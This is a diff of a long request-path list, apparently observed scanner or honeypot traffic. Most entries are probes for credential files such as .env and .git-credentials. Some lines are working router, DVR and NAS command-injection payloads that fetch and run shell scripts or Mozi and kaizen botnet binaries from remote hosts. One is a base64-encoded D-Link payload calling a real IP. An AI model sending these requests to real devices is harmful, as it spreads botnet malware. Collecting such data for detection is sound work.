@@ -263,8 +263,8 @@ index.html
 remote/login
 .env.staging.local
 .env.template
-.htpasswd
 Dr0v
+.htpasswd
 owa/auth/logon.aspx
 .git-credentials
 login.htm
@@ -425,6 +425,7 @@ swagger.json
 .env.2
 .s3cfg
 .ssh/authorized_keys
+GponForm/diag_Form?images/
 api/.env.local
 backup/.git/config
 composer.lock
@@ -435,7 +436,6 @@ webpages/login.html
 .ftpconfig
 .vscode/settings.json
 Gemfile.lock
-GponForm/diag_Form?images/
 backend/.env.local
 cms/.git/config
 config/.git/config
@@ -1486,6 +1486,7 @@ gcp/.env
 gemini.env
 global-protect/prelogin.esp
 globalprotect/login.esp
+goform/setUsbUnload
 graphql/.env
 grems-frontend/.env
 hasura/.env
@@ -2013,7 +2014,7 @@ gitlab-ci/.env
 gitlab/.env
 global.asa
 go.mod
-goform/setUsbUnload
+goform/formWsc
 google-ai.json
 google/service-account.json
 havoc/
@@ -5118,7 +5119,6 @@ go2growApi/payment/.env
 goform/WriteFacMac
 goform/exeCommand
 goform/fast_setting_wifi_set
-goform/formWsc
 goform/setSysAdm
 goform/set_prohibiting
 google-ai.yml
@@ -8247,6 +8247,8 @@ cfn-template.json
 cgi-bin/ExportSettings.sh
 cgi-bin/ViewLog.asp
 cgi-bin/c
+cgi-bin/mainfunction.cgi
+cgi-bin/nas_sharing.cgi?user=messagebus&passwd=&cmd=15&system=ZWNobyBETElOS09LO3dnZXQgLXFPLSBodHRwOi8vMTgxLjE1LjI0NC4xODYvY3NzL2ZvbnRzL2kuc2h8c2h8fC9iaW4vYnVzeWJveCB3Z2V0IC1xTy0gaHR0cDovLzE4MS4xNS4yNDQuMTg2L2Nzcy9mb250cy9pLnNofHNoO2VjaG8gRExJTktPSw%3D%3D
 cgi-bin/nas_sharing.cgi?user=messagebus&passwd=&cmd=15&system=aWQ=
 cgi-bin/network_tools
 cgi-bin/userLogin
@@ -8503,6 +8505,7 @@ development/.env?v=18e62111ad3564f8
 developmentserver/metadatauploader?CONTENTTYPE=MODEL&CLIENT=1
 device.rsp?opt=___S_O_S_T_R_E_A_MAX___&mdb=sos&mdc=wget+http%3A%2F%2F94.26.106.220%2Fbullshi
 device.rsp?opt=sys&cmd=___S_O_S_T_R_E_A_MAX___&mdb=sos&mdc=cd%20%2Ftmp%3Brm%20arm7%3B%20wget%20http%3A%2F%2F45.198.224.89%2Farm7%3B%20chmod%20777%20%2A%3B%20.%2Farm7%20dvr
+diag.html?images/
 disclaimer.php/.env
 dist.tar.gz
 dist/js
@@ -9353,6 +9356,7 @@ shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:41886/Mozi.a;chmod+777+Mozi.a;
 shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:45884/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws
 shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:51758/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws
 shell?cd+/tmp;wget+-q+http://127.0.0.1/a3f8d2/kaizen.mips+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws&&exit;wget+-q+http://127.0.0.1/a3f8d2/kaizen.mpsl+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws&&exit;wget+-q+http://127.0.0.1/a3f8d2/kaizen.arm7+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws&&exit;wget+-q+http://127.0.0.1/a3f8d2/kaizen.arm+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws
+shell?cmd=cd+/tmp;wget+-O+/tmp/.i+http://127.0.0.1/css/fonts/i.sh||/bin/busybox+wget+-O+/tmp/.i+http://127.0.0.1/css/fonts/i.sh;sh+/tmp/.i||/bin/busybox+sh+/tmp/.i
 site-backup.zip?v=18e6211c4ee12c48
 site.zip?v=18e6211c5dadc151
 site/.env?v=18e6211266a83631
